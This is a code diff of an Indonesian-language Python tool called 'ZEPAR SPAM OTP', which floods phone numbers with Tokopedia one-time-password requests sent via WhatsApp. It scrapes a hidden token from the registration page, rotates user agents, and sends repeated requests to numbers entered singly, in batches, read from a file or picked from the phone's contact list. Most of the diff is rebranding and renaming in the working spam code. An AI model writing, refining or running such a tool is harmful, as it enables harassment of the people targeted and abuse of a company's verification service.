@@ -2,9 +2,9 @@
 import requests,random,json,time,sys,os,re
 
 # -----------------------------------------------------------
-# Name: ZEPAR SPAM OTP
-# Feature: Tokopedia Only
-# Full Rebrand by eyeGPT
+# Nama Tool: ZEPAR SPAM OTP
+# Creator: Zepar
+# Feature: Tokopedia OTP Spam Only
 # ---------------------------------------------------------------
 
 # -----------------------WARNA----------------------------
@@ -26,7 +26,7 @@ class ZeparSpam:
         
     def tokped_spam(self):
         rands = random.choice(open('ua.txt').readlines()).split('\n')[0]
-        kirim = {
+        headers = {
             'User-Agent': rands,
             'Accept-Encoding': 'gzip, deflate',
             'Connection': 'keep-alive',
@@ -35,9 +35,9 @@ class ZeparSpam:
             'X-Requested-With': 'XMLHttpRequest',
             'Content-Type': 'application/x-www-form-urlencoded; charset=UTF-8'
         }
-        regist = requests.get('https://accounts.tokopedia.com/otp/c/page?otp_type=116&msisdn=' + self.nomer + '&ld=https%3A%2F%2Faccounts.tokopedia.com%2Fregister%3Ftype%3Dphone%26phone%3D{}%26status%3DeyJrIjp0cnVlLCJtIjp0cnVlLCJzIjpmYWxzZSwiYm90IjpmYWxzZSwiZ2MiOmZhbHNlfQ%253D%253D', headers=kirim).text
+        regist = requests.get('https://accounts.tokopedia.com/otp/c/page?otp_type=116&msisdn=' + self.nomer + '&ld=https%3A%2F%2Faccounts.tokopedia.com%2Fregister%3Ftype%3Dphone%26phone%3D{}%26status%3DeyJrIjp0cnVlLCJtIjp0cnVlLCJzIjpmYWxzZSwiYm90IjpmYWxzZSwiZ2MiOmZhbHNlfQ%253D%253D', headers=headers).text
         Token = re.search(r'\<input\ id=\"Token\"\ value=\"(.*?)\"\ type\=\"hidden\"\>', regist).group(1)
-        formulir = {
+        data = {
             "otp_type": "116",
             "msisdn": self.nomer,
             "tk": Token,
@@ -47,136 +47,131 @@ class ZeparSpam:
             "signature": "",
             "number_otp_digit": "6"
         }
-        req = requests.post('https://accounts.tokopedia.com/otp/c/ajax/request-wa', headers=kirim, data=formulir).text
+        req = requests.post('https://accounts.tokopedia.com/otp/c/ajax/request-wa', headers=headers, data=data).text
         if 'Anda sudah melakukan 3 kali pengiriman kode' in req:
-            return f'\x1b[91m[ZEPAR] Tokped {self.nomer} \x1b[91mFAIL!'
+            return f'\x1b[91m[FAIL] Zepar Spam -> {self.nomer} \x1b[91mLimit 3x'
         else:
-            return f'\x1b[92m[ZEPAR] Tokped {self.nomer} {h}SUCCESS!'
+            return f'\x1b[92m[SUCCESS] Zepar Spam -> {self.nomer} {h}OTP Terkirim'
 
-def lanjut():
+# ---------------------------Fungsi Utama---------------------------
+def apakah():
     while True:
-        pilih = str(input(k + '\tIngin lanjut? y/n : ' + h))
-        if pilih.lower() == 'y':
-            menu_serangan()
-        elif pilih.lower() == 'n':
-            print(p)
+        lan = str(input(k + '\tIngin lanjut? y/n : ' + h))
+        if lan.lower() == 'y':
+            menu_utama()
+        elif lan.lower() == 'n':
+            print(p + '\n\tTerima kasih telah menggunakan Zepar Spam OTP')
             break
         else:
             continue
 
+def single():
+    nomer = str(input(k + '\tNomor target : ' + h))
+    jm = int(input(k + '\tJumlah spam : ' + h))
+    dly = int(input(k + '\tJeda (detik) : ' + h))
+    print('\n')
+    for oo in range(jm):
+        z = ZeparSpam(nomer)
+        print('\t' + z.tokped_spam())
+        time.sleep(dly)
+    apakah()
+
+def multi():
+    daftar_nomer = []
+    jum = int(input(k + '\tJumlah nomor : ' + h))
+    for i in range(jum):
+        daftar_nomer.append(str(input(k + f'\tNomor ke-{i+1} : ' + h)))
+    spm = int(input(k + '\tJumlah spam per nomor : ' + h))
+    dly = int(input(k + '\tJeda (detik) : ' + h))
+    print('\n')
+    for i in range(spm):
+        for nomor in daftar_nomer:
+            z = ZeparSpam(nomor)
+            print('\t' + z.tokped_spam())
+        time.sleep(dly)
+    apakah()
+
 def dari_file():
-    nama_file = str(input(k + '\tNama file : ' + h))
-    if nama_file in os.listdir(os.getcwd()):
-        daftar_nomor = open(nama_file, 'r').readlines()
-        total_spam = int(input(k + '\tTotal spam per nomor : ' + h))
-        jeda = int(input(k + '\tJeda (detik) : ' + h))
-        for _ in range(total_spam):
-            for line in daftar_nomor:
-                nomor_target = line.split('\n')[0]
-                if nomor_target:
-                    penyerang = ZeparSpam(nomor_target)
-                    print('\t' + penyerang.tokped_spam())
-                    time.sleep(jeda)
-        lanjut()
+    fil = str(input(k + '\tNama file : ' + h))
+    if fil in os.listdir(os.getcwd()):
+        nomor_list = open(fil, 'r').readlines()
+        js = int(input(k + '\tJumlah spam per nomor : ' + h))
+        dly = int(input(k + '\tJeda (detik) : ' + h))
+        print('\n')
+        for _ in range(js):
+            for line in nomor_list:
+                nomor = line.split('\n')[0]
+                if nomor:
+                    z = ZeparSpam(nomor)
+                    print('\t' + z.tokped_spam())
+            time.sleep(dly)
+        apakah()
     else:
-        print(m + f'\tFile {nama_file} tidak ditemukan')
-
-def nomor_tunggal():
-    nomor_target = str(input(k + '\tNomor target : ' + h))
-    total_spam = int(input(k + '\tTotal spam : ' + h))
-    jeda = int(input(k + '\tJeda (detik) : ' + h))
-    for _ in range(total_spam):
-        penyerang = ZeparSpam(nomor_target)
-        print('\t' + penyerang.tokped_spam())
-        time.sleep(jeda)
-    lanjut()
-
-def banyak_nomor():
-    daftar_nomor = []
-    jumlah_target = int(input(k + '\tJumlah nomor : ' + h))
-    for i in range(jumlah_target):
-        daftar_nomor.append(str(input(k + f'\tNomor ke-{i+1} : ' + h)))
-    total_spam = int(input(k + '\tTotal spam per nomor : ' + h))
-    jeda = int(input(k + '\tJeda (detik) : ' + h))
-    for _ in range(total_spam):
-        for nomor_target in daftar_nomor:
-            penyerang = ZeparSpam(nomor_target)
-            print('\t' + penyerang.tokped_spam())
-        time.sleep(jeda)
-    lanjut()
+        print(m + f'\tFile {fil} tidak ditemukan')
 
 def dari_kontak():
-    os.system('termux-contact-list > .kontak_zepar')
-    kontak = json.loads(open('.kontak_zepar', 'r').read())
+    os.system('termux-contact-list > .zepar_contact')
+    kontak = json.loads(open('.zepar_contact', 'r').read())
     for idx, org in enumerate(kontak):
-        print(m + str(idx + 1) + ' ' + k + org['name'])
-    pilihan = int(input(u + '\tPilih nomor > ' + h)) - 1
-    nomor_target = kontak[pilihan]['number']
-    jeda = int(input(u + '\tJeda (detik) > ' + h))
-    for _ in range(int(input(u + '\tTotal spam : ' + h))):
-        penyerang = ZeparSpam(nomor_target)
-        print('\t' + penyerang.tokped_spam())
-        time.sleep(jeda)
-    lanjut()
+        print(m + str(idx+1) + ' ' + k + org['name'])
+    pilih = int(input(u + '\tPilih nomor > ' + h)) - 1
+    target = kontak[pilih]['number']
+    dly = int(input(u + '\tJeda (detik) > ' + h))
+    jumlah = int(input(u + '\tJumlah spam : ' + h))
+    print('\n')
+    for _ in range(jumlah):
+        z = ZeparSpam(target)
+        print('\t' + z.tokped_spam())
+        time.sleep(dly)
+    apakah()
 
 def banner():
     os.system('clear')
-    return f'''
-{b}╔════════════════════════════════════╗
-{b}║{h}       Z E P A R   S P A M   O T P       {b}║
-{b}║{k}          Tokopedia Killer            {b}║
-{b}╠════════════════════════════════════╣
-{b}║{u}  Created by : eyeGPT               {b}║
-{b}║{u}  Type       : OTP Spammer          {b}║
-{b}║{u}  Target     : Tokopedia Only       {b}║
-{b}╚════════════════════════════════════╝
-{p}'''
+    zepar_art = '''
+\x1b[94m
+╔═══════════════════════════════════════╗
+║                                       ║
+║   ███████╗███████╗██████╗  █████╗ ██████╗
+║   ╚══███╔╝██╔════╝██╔══██╗██╔══██╗██╔══██╗
+║     ███╔╝ █████╗  ██████╔╝███████║██████╔╝
+║    ███╔╝  ██╔══╝  ██╔═══╝ ██╔══██║██╔══██╗
+║    ███████╗███████╗██║     ██║  ██║██║  ██║
+║    ╚══════╝╚══════╝╚═╝     ╚═╝  ╚═╝╚═╝  ╚═╝
+║                                       ║
+║         SPAM OTP - TOKOPEDIA          ║
+║            Creator: Zepar             ║
+╚═══════════════════════════════════════╝
+\x1b[0m'''
+    print(zepar_art)
 
 def menu_utama():
-    print(banner())
-    print(b + '╔════════════════════════════════════╗')
-    print(b + '║' + h + '            MENU UTAMA              ' + b + '║')
-    print(b + '╠════════════════════════════════════╣')
-    print(b + '║' + m + ' 1' + bm + ' > Nomor Tunggal                ' + b + '║')
-    print(b + '║' + m + ' 2' + bm + ' > Banyak Nomor                  ' + b + '║')
-    print(b + '║' + m + ' 3' + bm + ' > Dari File                     ' + b + '║')
-    print(b + '║' + m + ' 4' + bm + ' > Dari Kontak (Termux)          ' + b + '║')
-    print(b + '║' + m + ' 0' + bm + ' > Kembali                       ' + b + '║')
-    print(b + '╚════════════════════════════════════╝')
-    pilih = str(input(b + '╚> ' + m + 'Pilih' + u + ' ▸ ' + h))
+    banner()
+    print(b + '╔════════════════════════════════╗')
+    print(b + '║' + h + '          ZEPAR SPAM OTP          ' + b + '║')
+    print(b + '╠════════════════════════════════╣')
+    print(b + '║' + m + '  [1] ' + bm + 'Single Target            ' + b + '║')
+    print(b + '║' + m + '  [2] ' + bm + 'Multi Target             ' + b + '║')
+    print(b + '║' + m + '  [3] ' + bm + 'Dari File                ' + b + '║')
+    print(b + '║' + m + '  [4] ' + bm + 'Dari Kontak (Termux)     ' + b + '║')
+    print(b + '║' + m + '  [0] ' + bm + 'Keluar                   ' + b + '║')
+    print(b + '╚════════════════════════════════╝')
+    
+    pilih = str(input(b + '╚═► ' + u + 'Pilih' + m + ' : ' + h))
+    
     if pilih == '1':
-        nomor_tunggal()
+        single()
     elif pilih == '2':
-        banyak_nomor()
+        multi()
     elif pilih == '3':
         dari_file()
     elif pilih == '4':
         dari_kontak()
     elif pilih == '0':
-        menu_serangan()
+        sys.exit()
     else:
         print(m + '             Pilihan salah')
-        time.sleep(2)
+        time.sleep(1)
         menu_utama()
 
-def menu_serangan():
-    print(banner())
-    print(b + '╔════════════════════════════════════╗')
-    print(b + '║' + h + '          ZEPAR READY              ' + b + '║')
-    print(b + '╠════════════════════════════════════╣')
-    print(b + '║' + m + ' 1' + bm + ' > Mulai Spam Tokopedia         ' + b + '║')
-    print(b + '║' + m + ' 0' + bm + ' > Keluar                       ' + b + '║')
-    print(b + '╚════════════════════════════════════╝')
-    while True:
-        pilih = str(input(b + '╚> ' + m + 'Pilih' + u + ' ▸ ' + h))
-        if pilih == '1':
-            menu_utama()
-            break
-        elif pilih == '0':
-            sys.exit()
-        else:
-            print(m + '             Pilihan salah')
-            continue
-
 if __name__ == '__main__':
-    menu_serangan()
+    menu_utama()
